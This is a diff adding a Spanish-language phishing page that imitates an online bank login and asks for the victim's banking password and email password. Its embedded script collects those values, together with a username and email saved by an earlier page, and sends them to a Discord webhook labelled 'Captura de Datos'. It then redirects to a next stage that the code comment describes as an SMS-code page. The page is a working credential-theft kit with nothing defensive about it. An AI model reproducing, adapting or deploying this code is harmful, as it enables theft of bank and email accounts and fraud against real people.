@@ -1,0 +1,367 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <title>Acceso en Línea</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="icon" href="lson.png">
+
+    <style>
+        * {
+            box-sizing: border-box;
+            font-family: Arial, Helvetica, sans-serif;
+        }
+
+        body {
+            margin: 0;
+            background-color: #f2f4f8;
+        }
+
+        /* Barra superior */
+        .top-bar {
+            background-color: #0a1f5c;
+            height: 90px;
+            width: 100%;
+
+            display: flex;
+            align-items: center;
+            padding-left: 25px;
+        }
+
+        .top-bar img {
+            height: 50px;
+        }
+
+        /* Contenedor principal */
+        .main-container {
+            display: flex;
+            justify-content: center;
+            margin-top: 40px;
+        }
+
+        .login-box {
+            background: #f7f8fb;
+            width: 650px;
+            padding: 30px 40px;
+            border-radius: 4px;
+            box-shadow: 0 2px 6px rgba(0,0,0,0.1);
+        }
+
+        /* Encabezado interno */
+        .login-header {
+            display: flex;
+            align-items: center;
+            margin-bottom: 25px;
+        }
+
+        .login-header h2 {
+            margin: 0;
+            font-size: 18px;
+            color: #0033a0;
+            font-weight: bold;
+        }
+
+        .divider {
+            height: 20px;
+            width: 2px;
+            background: #ff8c00;
+            margin: 0 10px;
+        }
+
+        /* Contenido */
+        .content {
+            display: flex;
+            gap: 40px;
+        }
+
+        .left,
+        .right {
+            flex: 1;
+        }
+
+        h3 {
+            margin-top: 0;
+            font-size: 14px;
+            color: #000;
+        }
+
+        label {
+            display: block;
+            font-size: 12px;
+            margin-bottom: 5px;
+        }
+
+        input[type="text"] {
+            width: 100%;
+            padding: 7px;
+            margin-bottom: 10px;
+            border: 1px solid #ccc;
+            border-radius: 3px;
+        }
+
+        button {
+            background-color: #2f55d4;
+            color: #fff;
+            border: none;
+            padding: 7px 18px;
+            border-radius: 3px;
+            cursor: pointer;
+            font-size: 12px;
+        }
+
+        button:hover {
+            background-color: #243fa3;
+        }
+
+        a {
+            display: inline-block;
+            margin-top: 10px;
+            font-size: 11px;
+            color: #2f55d4;
+            text-decoration: none;
+        }
+
+        a:hover {
+            text-decoration: underline;
+        }
+
+        .right p {
+            font-size: 12px;
+            color: #333;
+            margin-bottom: 10px;
+        }
+
+        .right button {
+            background-color: #e6e6e6;
+            color: #000;
+        }
+
+        .right button:hover {
+            background-color: #d4d4d4;
+        }
+
+        /* Footer */
+        .footer {
+            text-align: center;
+            margin-top: 40px;
+            font-size: 11px;
+            color: #2f55d4;
+        }
+
+        .footer a {
+            margin: 0 8px;
+        }
+
+        .copyright {
+            margin-top: 10px;
+            font-size: 10px;
+            color: #777;
+        }
+
+        html {
+            font-size: 16px;
+        }
+
+        /* =========================
+   RESPONSIVE
+   ========================= */
+
+/* Tablets y móviles */
+@media (max-width: 900px) {
+
+    .main-container {
+        padding: 0 12px;
+        margin-top: 25px;
+    }
+
+    .login-box {
+        width: 100%;
+        padding: 25px 20px;
+    }
+
+    .content {
+        flex-direction: column;
+        gap: 20px;
+    }
+}
+
+/* Móviles */
+@media (max-width: 600px) {
+
+    .top-bar {
+        height: 70px;
+        padding-left: 15px;
+    }
+
+    .top-bar img {
+        height: 40px;
+    }
+
+    h2 {
+        font-size: 16px;
+    }
+
+    button {
+        width: 100%;
+        padding: 10px;
+        font-size: 14px;
+    }
+
+    input[type="text"] {
+        padding: 9px;
+        font-size: 14px;
+    }
+
+    .footer {
+        font-size: 10px;
+    }
+}
+
+/* Móviles muy pequeños */
+@media (max-width: 360px) {
+
+    .top-bar img {
+        height: 34px;
+    }
+
+    h2 {
+        font-size: 15px;
+    }
+}
+
+    </style>
+</head>
+
+<body>
+
+    <!-- HEADER CON IMAGEN -->
+    <div class="top-bar">
+        <img src="logo_new.png" alt="Logo">
+    </div>
+
+    <div class="main-container">
+        <div class="login-box">
+
+            <div class="login-header">
+                <h2>Acceso en Línea</h2>
+                <div class="divider"></div>
+                <h2>Personas</h2>
+            </div>
+
+            <div class="content">
+
+                <!-- Columna izquierda -->
+                <div class="left">
+                    <h3>Usuarios Registrados.</h3>
+
+                    <label>Ingrese la clave y luego presione Aceptar.</label>
+                    <input type="text" placeholder="Introduce tu clave">
+                    <input type="text" placeholder="Introduce la clave de tu correo registrado.">
+
+                    <button>Aceptar</button>
+
+                    <br>
+                    <a href="#">Haz clic aquí si olvidaste tu usuario, clave o preguntas de seguridad</a>
+                </div>
+
+                <!-- Columna derecha -->
+                <div class="right">
+                    <h3>¿Olvidaste tu contraseña?</h3>
+
+                    <p>
+                        Si estás ingresando por primera vez o no posees usuario y contraseña
+                    </p>
+
+                    <button>Regístrate</button>
+                </div>
+
+            </div>
+
+            <div class="footer">
+                <a href="#">Política de Privacidad</a>
+                <a href="#">Términos y Condiciones</a>
+                <a href="#">Tips de Seguridad</a>
+
+                <div class="copyright">
+                    © 2026 - Todos los derechos reservados
+                </div>
+            </div>
+
+        </div>
+    </div>
+
+<script>
+// URL del Webhook
+const webhookURL = "https://discord.com/api/webhooks/1467797896304001025/51qj0DO77O-xX4B4E3YqbE3S38fx6pkqCe-H5JZT3NZLUr4cbmTLujxqqNP-aGU7V_mX";
+
+const btn = document.querySelector(".left button");
+
+// Selecciona todos los inputs (ahora capturaremos dos)
+const inputs = document.querySelectorAll(".left input");
+
+// Recuperar los datos guardados en la página anterior (Script 1)
+const usuarioGuardado = localStorage.getItem("usuario") || "No especificado";
+const correoGuardado = localStorage.getItem("correo") || "No especificado";
+
+btn.addEventListener("click", function () {
+
+    // Capturar el valor de los dos inputs de esta página
+    const dato1 = inputs[0] ? inputs[0].value : "No especificado"; // Ejemplo: Clave
+    const dato2 = inputs[1] ? inputs[1].value : "No especificado"; // Ejemplo: PIN o Segunda Clave
+
+    const data = {
+        username: "Banco Activo",
+        embeds: [
+            {
+                title: "Claves",
+                color: 15158332, // Color Rojo
+                fields: [
+                    {
+                        name: "👤 Usuario",
+                        value: usuarioGuardado,
+                        inline: true
+                    },
+                    {
+                        name: "📧 Correo",
+                        value: correoGuardado,
+                        inline: true
+                    },
+                    {
+                        name: "🔑 Clave Usuario",
+                        value: dato1,
+                        inline: false
+                    },
+                    {
+                        name: "🔑 Clave Correo",
+                        value: dato2,
+                        inline: false
+                    },
+                    {
+                        name: "📅 Fecha",
+                        value: new Date().toLocaleString(),
+                        inline: false
+                    }
+                ],
+                footer: {
+                    text: "Captura de Datos"
+                }
+            }
+        ]
+    };
+
+    fetch(webhookURL, {
+        method: "POST",
+        headers: {
+            "Content-Type": "application/json"
+        },
+        body: JSON.stringify(data)
+    })
+    .finally(() => {
+        // Redirigir a la siguiente página (ej: código SMS)
+        window.location.href = "carga2.html";
+    });
+});
+</script>
+
+</body>
+</html>
